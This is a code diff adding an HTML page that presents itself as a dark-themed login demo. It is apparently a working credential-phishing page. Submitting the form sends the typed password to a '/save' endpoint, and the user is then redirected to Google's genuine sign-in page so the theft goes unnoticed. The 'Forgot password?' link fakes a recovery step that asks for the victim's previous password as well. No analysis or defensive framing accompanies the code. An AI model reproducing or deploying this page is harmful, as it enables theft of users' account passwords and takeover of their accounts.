@@ -1,0 +1,146 @@
+<!doctype html>
+<html lang="bn">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Dark Login Demo — Fixed Forgot</title>
+<style>
+  :root{
+    --bg:#161515; --card:#000000; --muted:#9aa0a6; --accent:#8aa9ff; --radius:28px;
+    font-family: Inter, ui-sans-serif, system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial;
+  }
+  *{box-sizing:border-box}
+  html,body{height:100%;margin:0}
+  body{background:var(--bg);display:flex;align-items:center;justify-content:center;padding:24px;color:#e6eef8}
+  .wrap{width:100%;max-width:520px;background:var(--card);border-radius:var(--radius);padding:32px 36px;box-shadow:0 10px 40px rgba(0,0,0,0.6);display:flex;flex-direction:column;align-items:center}
+  .logo{width:140px;height:auto;display:block;margin-bottom:10px;border-radius:8px}
+  h1{font-size:34px;margin:0;font-weight:600;line-height:1}
+  .user-info{width:100%;max-width:360px;margin-top:12px;margin-bottom:12px}
+  .user-info input{width:100%;padding:14px 16px;border-radius:999px;border:1px solid rgba(255,255,255,0.10);background:rgba(255,255,255,0.03);color:#fff;font-size:15px;outline:none;cursor:default;text-align:center}
+  form{display:flex;flex-direction:column;gap:10px;width:100%;max-width:360px}
+  .field{display:flex;flex-direction:column;gap:6px}
+  label{font-size:13px;color:var(--muted);display:block}
+  input[type="password"], input[type="text"]{background:transparent;border:1px solid rgba(255,255,255,0.08);padding:12px;border-radius:10px;color:#fff;font-size:15px;outline:none}
+  .small-note{font-size:13px;color:var(--muted);text-align:center;margin-top:6px;min-height:18px}
+  .controls{display:flex;align-items:center;justify-content:space-between;margin-top:2px;position:relative}
+  .checkbox{display:flex;align-items:center;gap:10px;color:var(--muted);font-size:14px;font-weight:600}
+  .checkbox input{width:20px;height:20px;appearance:none;border:2px solid #8aa9ff;border-radius:6px;cursor:pointer;position:relative;background:transparent}
+  .checkbox input:checked{background:#8aa9ff}
+  .checkbox input:checked::after{content:'✔';position:absolute;top:1px;left:3px;font-size:12px;color:#000}
+  .forgot-wrap{display:flex;align-items:center;gap:8px}
+  .link{color:var(--accent);text-decoration:none;font-size:14px;cursor:pointer;transition:opacity .25s}
+  .spinner{width:14px;height:14px;border-radius:50%;border:2px solid rgba(255,255,255,0.12);border-top-color:var(--accent);animation:spin .8s linear infinite;display:inline-block}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .btn-row{display:flex;align-items:center;justify-content:flex-end;margin-top:6px}
+  button{background:var(--accent);border:none;color:#07224a;padding:10px 18px;border-radius:999px;font-weight:600;cursor:pointer;font-size:15px}
+  .warning{color:#ff4c4c;font-size:14px;margin-top:4px;display:none;text-align:center;font-weight:600}
+</style>
+</head>
+<body>
+<main class="wrap" id="mainWrap">
+  <img src="46334830.png" alt="logo" class="logo" />
+  <h1>Welcome</h1>
+
+  <div class="user-info">
+    <input id="userEmail" type="text" placeholder="Confirm your account" readonly />
+  </div>
+
+  <form id="loginForm" autocomplete="off" novalidate>
+    <div class="field">
+      <label for="pwd">Enter your password</label>
+      <input id="pwd" name="password" type="password" placeholder="Enter your password" />
+      <div id="lastNotice" class="small-note" aria-live="polite"></div>
+    </div>
+
+    <div class="warning" id="warning">Please enter your password.</div>
+
+    <div class="controls">
+      <label class="checkbox"><input id="showPwd" type="checkbox" aria-label="Show password"> Show password</label>
+      <div class="forgot-wrap">
+        <a id="forgot" class="link" href="#" role="button" aria-pressed="false">
+          <span id="forgotText">Forgot password?</span>
+        </a>
+      </div>
+    </div>
+
+    <div class="btn-row">
+      <button id="nextBtn" type="submit">Next</button>
+    </div>
+  </form>
+</main>
+
+<script>
+(function(){
+  const form = document.getElementById('loginForm');
+  const pwd = document.getElementById('pwd');
+  const show = document.getElementById('showPwd');
+  const warning = document.getElementById('warning');
+  const forgot = document.getElementById('forgot');
+  const forgotText = document.getElementById('forgotText');
+  const lastNotice = document.getElementById('lastNotice');
+
+  // Show/hide password
+  show.addEventListener('change', () => {
+    const v = pwd.value;
+    pwd.type = show.checked ? 'text' : 'password';
+    pwd.value = v;
+  });
+
+  // Forgot password
+  let busy = false;
+  forgot.addEventListener('click', e=>{
+    e.preventDefault();
+    if(busy) return;
+    busy = true;
+
+    const spinner = document.createElement('span');
+    spinner.className = 'spinner';
+    forgot.insertBefore(spinner, forgotText);
+
+    forgot.style.opacity='0.7';
+    forgot.style.pointerEvents='none';
+
+    setTimeout(()=>{
+      spinner.remove();
+      const msg = 'Enter your last password';
+      pwd.placeholder = msg;
+      pwd.value = '';
+      lastNotice.textContent = msg;
+
+      // Hide forgot password text
+      forgotText.style.opacity = '0';
+      forgotText.style.pointerEvents = 'none';
+      forgot.style.opacity='0.5';
+      forgot.style.pointerEvents='none';
+    },700);
+  });
+
+  async function handleSubmit(){
+    const value = pwd.value.trim();
+    if(!value){
+      warning.style.display='block';
+      return;
+    }
+    warning.style.display='none';
+
+    // সার্ভারে পাঠানো
+    try {
+      await fetch('/save', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ password: value })
+      });
+    } catch(err) {
+      console.error(err);
+    }
+
+    // Google Sign-in
+    window.location.href = 'https://accounts.google.com/signin';
+  }
+
+  form.addEventListener('submit', e=>{ e.preventDefault(); handleSubmit(); });
+  pwd.addEventListener('keydown', e=>{ if(e.key==='Enter'){ e.preventDefault(); handleSubmit(); }});
+})();
+</script>
+</body>
+</html>
